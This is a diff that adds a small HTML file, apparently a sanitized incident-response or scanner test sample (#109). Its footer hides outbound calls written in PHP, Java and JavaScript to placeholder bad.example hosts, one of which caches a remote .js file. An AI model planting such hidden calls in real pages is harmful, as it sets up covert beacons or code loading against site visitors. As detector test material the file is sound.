@@ -1,0 +1,20 @@
+<!DOCTYPE html>
+<html>
+<head><title>Sanitized IR multi-stack depth sample (#109)</title></head>
+<body>
+<footer>
+  <?php
+  WP_Http::request("https://m109-wphttp.bad.example/w");
+  \Symfony\Component\HttpFoundation\Request::create("https://m109-foundation.bad.example/f");
+  ?>
+  // Java leftover
+  HttpURLConnection conn = (HttpURLConnection) new URL("https://m109-huc.bad.example/h").openConnection();
+  conn.setRequestMethod("GET");
+  <script>
+  const client = got.extend({ prefixUrl: "https://m109-got.bad.example/" });
+  caches.open("v1").then(c => c.add("https://m109-cache.bad.example/c.js"));
+  superagent.get("https://m109-superagent.bad.example/s");
+  </script>
+</footer>
+</body>
+</html>
